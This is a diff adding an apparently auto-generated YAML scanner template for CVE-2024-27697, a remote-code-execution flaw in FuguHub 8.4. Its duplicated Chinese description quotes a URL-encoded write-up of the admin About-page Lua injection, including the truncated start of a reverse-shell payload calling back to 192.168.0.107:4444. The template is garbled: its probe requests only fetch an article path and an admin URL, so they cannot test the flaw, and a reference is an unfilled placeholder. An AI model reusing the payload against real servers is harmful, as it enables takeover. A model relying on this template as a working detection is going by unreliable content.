@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-6451'
+Name: 'CVE-2024-27697-'
+CVEId: 'CVE-2024-27697'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/articles/FuguHub-for-Debian%60'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/articles/FuguHub-for-Debian`'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/rtl/protected/admin/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2024-27697-
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E# FuguHub 8.4验证RCE%3C/h1%3E
+  %3Cp%3EFuguhub是一款云媒体服务器软件。测试的版本是此链接中的Debian版本：%3Cbr%3E
+  ' %3Ca href="https://fuguhub.com/articles/FuguHub-for-Debian%60"%3Ehttps://fuguhub.com/articles/FuguHub-for-Debian`%3C/a%3E Real Time Logic LLC FuguHub v.8.4中的一个问题允许本地攻击者通过精心设计的脚本执行任意代码到管理者面板的关于页面。%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Ch3%3E安装步骤 ：%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ewget FuguHub.com/install/FuguHub.linux.install
+  chmod +x FuguHub.linux.install
+  sudo ./FuguHub.linux.install
+  %3C/pre%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3E关于页面是一个可编辑的lua页面，其内容可以通过管理员面板更改。vunlerability将用lua编写的反向shell插入到About页面中，登录和注销的用户都可以查看该页面%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Ch3%3E利用过程%3C/h3%3E
+  %3Cp%3EFuguHub提示用户创建管理员用户，这也可以在此页面上完成：' http://127.0.0.1/rtl/protected/admin/ 创建后，管理员可以在此链接上自定义服务器：http://127.0.0.1/rtl/protected/admin/customize.lsp这允许用户编辑“About”页面，我们可以看到该页面有一个lua代码部分，我们可以将代码注入其中%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Ch3%3E有效载荷%3C/h3%3E
+  %3Cp%3E以下是一个有效负载示例：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<?lsp if request:method() == "GET" then ?>
+   <?lsp 
+   local host, port = "192.168.0.107", 4444
+   local socket = require("socket")
+   local tcp = socket.tcp()
+   local io = require("
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-14243）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=114243
+  https://github.com/SanjinDedic/FuguHub-8.4-Authenticated-RCE-CVE-2024-27697
+  http://{args.rhost}:{args.rport}
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2024-27697-
+    Description: |
+      【语料描述】CVE-2024-27697-
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E# FuguHub 8.4验证RCE%3C/h1%3E
+      %3Cp%3EFuguhub是一款云媒体服务器软件。测试的版本是此链接中的Debian版本：%3Cbr%3E
+      ' %3Ca href="https://fuguhub.com/articles/FuguHub-for-Debian%60"%3Ehttps://fuguhub.com/articles/FuguHub-for-Debian`%3C/a%3E Real Time Logic LLC FuguHub v.8.4中的一个问题允许本地攻击者通过精心设计的脚本执行任意代码到管理者面板的关于页面。%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Ch3%3E安装步骤 ：%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ewget FuguHub.com/install/FuguHub.linux.install
+      chmod +x FuguHub.linux.install
+      sudo ./FuguHub.linux.install
+      %3C/pre%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3E关于页面是一个可编辑的lua页面，其内容可以通过管理员面板更改。vunlerability将用lua编写的反向shell插入到About页面中，登录和注销的用户都可以查看该页面%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Ch3%3E利用过程%3C/h3%3E
+      %3Cp%3EFuguHub提示用户创建管理员用户，这也可以在此页面上完成：' http://127.0.0.1/rtl/protected/admin/ 创建后，管理员可以在此链接上自定义服务器：http://127.0.0.1/rtl/protected/admin/customize.lsp这允许用户编辑“About”页面，我们可以看到该页面有一个lua代码部分，我们可以将代码注入其中%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Ch3%3E有效载荷%3C/h3%3E
+      %3Cp%3E以下是一个有效负载示例：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<?lsp if request:method() == "GET" then ?>
+       <?lsp 
+       local host, port = "192.168.0.107", 4444
+       local socket = require("socket")
+       local tcp = socket.tcp()
+       local io = require("
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-14243）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-14243)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-14243). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
